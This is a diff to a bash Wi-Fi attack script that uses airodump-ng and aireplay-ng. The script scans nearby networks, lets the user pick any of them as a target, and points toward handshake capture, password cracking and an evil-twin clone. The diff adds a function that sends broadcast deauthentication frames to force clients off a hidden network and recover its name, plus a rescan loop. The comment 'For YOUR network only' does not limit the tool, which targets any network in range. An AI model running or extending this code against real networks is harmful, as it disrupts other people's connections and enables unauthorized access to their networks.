@@ -15,6 +15,7 @@ SCAN_SECS="${SCAN_SECS:-15}"             # network-scan duration
 CLIENT_SCAN_SECS="${CLIENT_SCAN_SECS:-10}" # client/station enumeration duration
 CAP_ROUNDS="${CAP_ROUNDS:-12}"           # handshake-capture attempts
 ROUND_SECS="${ROUND_SECS:-8}"            # seconds per capture round
+REVEAL_SECS="${REVEAL_SECS:-30}"         # max seconds to spend de-cloaking a hidden ESSID
 PWLEN_DEFAULT="${PWLEN_DEFAULT:-8}"      # default numeric password length
 
 # pick the first wordlist that actually exists as the prompt's default; you can
@@ -44,42 +45,27 @@ die()  { printf '\n\033[1;31mERROR:\033[0m %s\n' "$*" >&2; exit 1; }
 ask()  { local a; read -rp $'\n'"$1"' [y/N] ' a; [[ "$a" =~ ^[Yy]$ ]]; }
 
 # ---- progress UI ------------------------------------------------------------
-# A small animated "..." (like a think-indicator) so a wait never looks frozen,
-# instead of a static cursor block sitting on a blank line.
-_DOTS=('   ' '.  ' '.. ' '...')
-
-# countdown SECS [label] — tick SECS..1 down in real time, in place, with dots.
-# One whole second per decrement (4 dot-frames x 0.25s). Honours a global
-# STOP=1 (set by wireshark.sh on Ctrl+C) to bail out immediately.
+# countdown SECS [label] — tick SECS..1 down in real time, in place, so a wait
+# never looks frozen. Honours a global STOP=1 (set by wireshark.sh on Ctrl+C).
 countdown() {
-    local secs="$1" label="${2:-waiting}" t f
+    local secs="$1" label="${2:-waiting}" t
     # not a terminal (piped/logged)? skip the redraws, just wait quietly.
     if [ ! -t 1 ]; then log "$label (${secs}s)..."; sleep "$secs" || true; return 0; fi
     t="$secs"
     while [ "$t" -gt 0 ]; do
-        for f in 0 1 2 3; do
-            [ "${STOP:-0}" = 1 ] && { printf '\r\033[K'; return 0; }
-            printf '\r\033[1;36m  %s\033[0m \033[1m%2ds\033[0m%s ' "$label" "$t" "${_DOTS[$f]}"
-            sleep 0.25 || true
-        done
+        [ "${STOP:-0}" = 1 ] && { printf '\r\033[K'; return 0; }
+        printf '\r\033[1;36m  %s\033[0m \033[1m%2ds\033[0m ' "$label" "$t"
+        sleep 1 || true
         t=$((t - 1))
     done
     printf '\r\033[K'
 }
 
-# spin PID [label] — animated dots while PID runs, for indeterminate waits
-# (a background scan/convert of unknown duration). Returns PID's exit status.
+# spin PID [label] — wait for a background job of unknown duration (convert).
 spin() {
-    local pid="$1" label="${2:-working}" i=0 rc=0
-    # not a terminal? just wait for the job, no animation.
-    if [ ! -t 1 ]; then log "$label..."; wait "$pid" 2>/dev/null || rc=$?; return "$rc"; fi
-    while kill -0 "$pid" 2>/dev/null; do
-        [ "${STOP:-0}" = 1 ] && break
-        printf '\r\033[1;36m  %s\033[0m%s ' "$label" "${_DOTS[$((i % 4))]}"
-        i=$((i + 1)); sleep 0.25 || true
-    done
+    local pid="$1" label="${2:-working}" rc=0
+    log "$label..."
     wait "$pid" 2>/dev/null || rc=$?
-    printf '\r\033[K'
     return "$rc"
 }
 
@@ -114,42 +100,111 @@ start_monitor() {
     printf '%s' "$mon"
 }
 
+# reveal_hidden <bssid> <channel> — try to de-cloak a hidden network's name.
+# A hidden AP just omits its ESSID from beacons; the name is NOT encrypted and
+# leaks in the clear whenever a client associates or probes. So we lock onto the
+# BSSID+channel and send short deauths to nudge any connected device to
+# reconnect, then read the ESSID airodump recovers from the reassociation.
+# Sets REVEALED to the name on success (empty on failure). For YOUR network only.
+REVEALED=""
+reveal_hidden() {
+    local bssid="$1" ch="$2" tmp csv name line t=0
+    REVEALED=""
+    log "De-cloaking hidden network $bssid (ch $ch) for up to ${REVEAL_SECS}s..."
+    log "Reconnect a device to '$bssid' now (toggle its Wi-Fi) to speed this up."
+    tmp="$(mktemp)"
+    sudo airodump-ng --bssid "$bssid" --channel "$ch" \
+        --output-format csv --write "$tmp" "$MON_IFACE" >/dev/null 2>&1 &
+    local ad=$!
+    csv="$tmp-01.csv"
+    while [ "$t" -lt "$REVEAL_SECS" ]; do
+        # a broadcast deauth knocks associated clients off so they re-probe,
+        # carrying the real ESSID in the reassociation frames.
+        sudo aireplay-ng --deauth 3 -a "$bssid" "$MON_IFACE" >/dev/null 2>&1 || true
+        countdown 5 "Revealing hidden name"
+        t=$((t + 5))
+        [[ -s "$csv" ]] || continue
+        name=""
+        while IFS= read -r line; do
+            [[ -n "$line" ]] && { name="$line"; break; }
+        done < <(awk -F',' -v b="$bssid" '
+            /Station MAC/ { exit }
+            $1 ~ /^ *([0-9A-Fa-f]{2}:){5}/ {
+                g=$1; gsub(/^ +| +$/,"",g)
+                if (toupper(g)==toupper(b)) { e=$14; gsub(/^ +| +$/,"",e); print e }
+            }' "$csv")
+        if [[ -n "$name" ]]; then REVEALED="$name"; break; fi
+    done
+    sudo kill "$ad" 2>/dev/null || true
+    wait "$ad" 2>/dev/null || true
+    rm -f "$tmp" "$tmp"-*.csv 2>/dev/null || true
+    if [[ -n "$REVEALED" ]]; then
+        log "Revealed ESSID: '$REVEALED'"
+    else
+        log "Could not reveal the name — no client associated in time."
+        log "The handshake attack still works by BSSID; only the evil-twin clone needs the name."
+    fi
+}
+
 # scan with MON_IFACE, list the 10 strongest APs, let the user pick one.
 # sets BSSID CHANNEL ESSID SAFE_ESSID SESSION CAP HC22000
 scan_and_select() {
-    log "Scanning for ${SCAN_SECS}s..."
-    TMP="$(mktemp)"
-    sudo timeout "$SCAN_SECS" airodump-ng \
-        --output-format csv --write "$TMP" "$MON_IFACE" >/dev/null 2>&1 &
-    local scan_pid=$!
-    countdown "$SCAN_SECS" "Scanning networks"
-    wait "$scan_pid" 2>/dev/null || true
-    local csv="$TMP-01.csv"
-    [[ -s "$csv" ]] || die "no scan results (is the adapter working?)"
+    local csv scan_pid i n pwr bssid ch essid sel
+    # Scan/list loop: you can rescan as many times as you want — handy if you
+    # don't like the 10 shown, or you move to a different spot for better signal.
+    while :; do
+        log "Scanning for ${SCAN_SECS}s..."
+        rm -f "$TMP" "$TMP"-*.csv 2>/dev/null || true   # clear any previous rescan
+        TMP="$(mktemp)"
+        sudo timeout "$SCAN_SECS" airodump-ng \
+            --output-format csv --write "$TMP" "$MON_IFACE" >/dev/null 2>&1 &
+        scan_pid=$!
+        countdown "$SCAN_SECS" "Scanning networks"
+        wait "$scan_pid" 2>/dev/null || true
+        csv="$TMP-01.csv"
 
-    mapfile -t NETS < <(awk -F',' '
-        /Station MAC/ { exit }
-        NF >= 14 && $1 ~ /^ *([0-9A-Fa-f]{2}:){5}/ {
-            for (i=1;i<=14;i++) gsub(/^ +| +$/,"",$i)
-            if ($4 ~ /^[0-9]+$/)
-                printf "%d\t%s\t%s\t%s\n", ($9==""?-99:$9), $1, $4, ($14==""?"<hidden>":$14)
-        }' "$csv" | sort -t$'\t' -k1 -rn | head -10)
-    [[ "${#NETS[@]}" -gt 0 ]] || die "no networks found"
+        NETS=()
+        [[ -s "$csv" ]] && mapfile -t NETS < <(awk -F',' '
+            /Station MAC/ { exit }
+            NF >= 14 && $1 ~ /^ *([0-9A-Fa-f]{2}:){5}/ {
+                for (i=1;i<=14;i++) gsub(/^ +| +$/,"",$i)
+                if ($4 ~ /^[0-9]+$/)
+                    printf "%d\t%s\t%s\t%s\n", ($9==""?-99:$9), $1, $4, ($14==""?"<hidden>":$14)
+            }' "$csv" | sort -t$'\t' -k1 -rn | head -10)
 
-    printf '\n  %-3s %-18s %-4s %-6s %s\n' "#" "BSSID" "CH" "PWR" "ESSID"
-    printf '  %s\n' "------------------------------------------------------------"
-    local i=1 n
-    for n in "${NETS[@]}"; do
-        IFS=$'\t' read -r pwr bssid ch essid <<< "$n"
-        printf '  %-3s %-18s %-4s %-6s %s\n' "$i" "$bssid" "$ch" "$pwr" "$essid"
-        ((i++))
+        if [[ "${#NETS[@]}" -eq 0 ]]; then
+            log "No networks found this time."
+        else
+            printf '\n  %-3s %-18s %-4s %-6s %s\n' "#" "BSSID" "CH" "PWR" "ESSID"
+            printf '  %s\n' "------------------------------------------------------------"
+            i=1
+            for n in "${NETS[@]}"; do
+                IFS=$'\t' read -r pwr bssid ch essid <<< "$n"
+                printf '  %-3s %-18s %-4s %-6s %s\n' "$i" "$bssid" "$ch" "$pwr" "$essid"
+                ((i++)) || true
+            done
+        fi
+
+        read -rp $'\nPick a network number, or [r] to rescan: ' sel
+        if [[ "$sel" =~ ^[Rr]$ ]]; then
+            log "Rescanning — move to a new spot now if you want different networks."
+            continue
+        fi
+        if [[ "$sel" =~ ^[0-9]+$ && "$sel" -ge 1 && "$sel" -le "${#NETS[@]}" ]]; then
+            break
+        fi
+        log "Not a valid choice — type a number from the list, or 'r' to rescan."
     done
-
-    local sel
-    read -rp $'\nPick a network number: ' sel
-    [[ "$sel" =~ ^[0-9]+$ && "$sel" -ge 1 && "$sel" -le "${#NETS[@]}" ]] || die "invalid selection"
     IFS=$'\t' read -r _ BSSID CHANNEL ESSID <<< "${NETS[$((sel-1))]}"
     log "Target: $ESSID  ($BSSID, ch $CHANNEL)"
+
+    # Hidden network? Offer to de-cloak the name before going further.
+    if [[ "$ESSID" == "<hidden>" ]]; then
+        if ask "'$BSSID' is hidden. Try to reveal its real name first?"; then
+            reveal_hidden "$BSSID" "$CHANNEL"
+            [[ -n "$REVEALED" ]] && ESSID="$REVEALED"
+        fi
+    fi
 
     SAFE_ESSID="$(tr -cd '[:alnum:]_.-' <<< "$ESSID")"; SAFE_ESSID="${SAFE_ESSID:-target}"
     SESSION="$OUT"
